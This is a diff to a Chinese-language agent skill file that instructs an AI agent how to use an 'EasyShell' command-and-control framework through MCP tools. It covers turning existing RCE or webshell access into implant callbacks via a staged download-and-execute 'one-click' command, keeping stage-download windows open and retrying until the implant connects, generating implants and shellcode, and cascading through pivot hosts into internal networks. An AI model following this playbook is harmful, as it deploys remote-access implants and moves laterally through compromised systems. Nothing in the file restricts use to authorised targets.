@@ -18,16 +18,21 @@ description: >-
 已经有 RCE / 命令注入 / webshell / 已上线植入体时，不要生成文件再想办法上传，
 也不要开 Web 投递：
 
-1. `easyshell_list_listeners()` 确认有 open 的监听器，记下 `protocol://connectAddress`；
-2. 在 TeamServer 控制台对该监听器开「一键上线」，拿到那一条上线命令（分阶段下载并执行的一行命令）；
+1. `easyshell_list_listeners()` 确认有 open 的监听器，记下 `listenAddress` 与 `protocol://connectAddress`；
+2. `easyshell_oneclick_command("0.0.0.0:8080", os_name="windows")` —— 直接出那条上线命令
+   （与控制台「一键上线」同款，工具会顺手开好 15 分钟窗口）；只要窗口不要命令就用
+   `easyshell_listener_stage_unlock("0.0.0.0:8080", 900)`；
 3. 把这条命令**直接在目标上执行**（走已有的 `easyshell_exec_cmd` / webshell / RCE 通道）；
 4. `easyshell_list_clients(online_only=True)` 轮询确认上线。
 
-**一键上线有窗口期**：默认是临时开放的分阶段下载路径，过时即失效。
+**一键上线有窗口期**：`GET <connectAddress><one_click_stage_path>[/win]` 只在「系统设置
+`one_click_stage_enabled`（永久）」或「该监听器临时窗口」内放行，否则 **404**。
+窗口默认 **900 秒（15 分钟）**、上限 3600 秒、只存在内存里（TeamServer 重启即失效）。
 
 - 能动 TeamServer 系统设置时：打开「监听器一键上线（永久）」，让下载路径长期有效；
 - 动不了设置时：**临时开启并让它一直运行到上线为止** —— 开窗后立刻执行命令，
-  窗口内反复 `easyshell_list_clients` 确认；没上线就**重新开窗再试**，不要只发一次就判定失败；
+  窗口内反复 `easyshell_list_clients` 确认；没上线就**重新 `easyshell_oneclick_command` 取新命令**
+  （别复用上一条：窗口过期后那条 URL 直接 404，Windows 落地名也每次都换），不要只发一次就判定失败；
   确认上线（或确认放弃）后再按需关闭，别把下载路径长期裸奔。
 
 下面第二～四节的「文件投递 / Web 投递 / 钓鱼附件」都是**目标没有执行能力**时的下策。
@@ -44,7 +49,7 @@ description: >-
 
 | 投递方式 | 适用场景 | MCP 工具 |
 |----------|----------|----------|
-| **一键上线（首选）** | **已在目标上有命令执行能力** | TeamServer 控制台开「一键上线」→ 命令直接在目标执行 |
+| **一键上线（首选）** | **已在目标上有命令执行能力** | `easyshell_oneclick_command`（含 15 分钟窗口） |
 | 客户端生成 PE/ELF | 手工投递、U 盘 | `easyshell_gen_payload` |
 | Web 投递 | 目标自己下载（无执行能力时） | `easyshell_start_webdelivery` |
 | Shellcode | 注入/加载器 | `easyshell_gen_shellcode` |
@@ -74,8 +79,14 @@ easyshell_gen_payload(
 | arch_type | amd64 / 386 / arm64 |
 | implant_lang | rust（默认，跨平台）/ go（仅 Windows） |
 | legacy_upx | UPX 体积压缩（可能增加查杀特征） |
+| outbound_proxy | **级联必填**：跳板机上的桥地址 `tcp://跳板机IP:桥端口`（`easyshell_cascade_bridge` 返回） |
 
 生成物为已 patch 监听器地址的植入体，可直接投递。
+
+> 级联（内网子机连不到 TeamServer）时：`listener` 仍填 TeamServer 的 C2 地址，
+> **`outbound_proxy` 必须填桥地址**；漏了它，客户端就是直连载荷，内网子机永远上不来。
+> 不知道怎么送过去时不要自己拼投递：直接 `easyshell_cascade_deliver`（见 easyshell-lateral 5.1）。
+
 
 ---
 
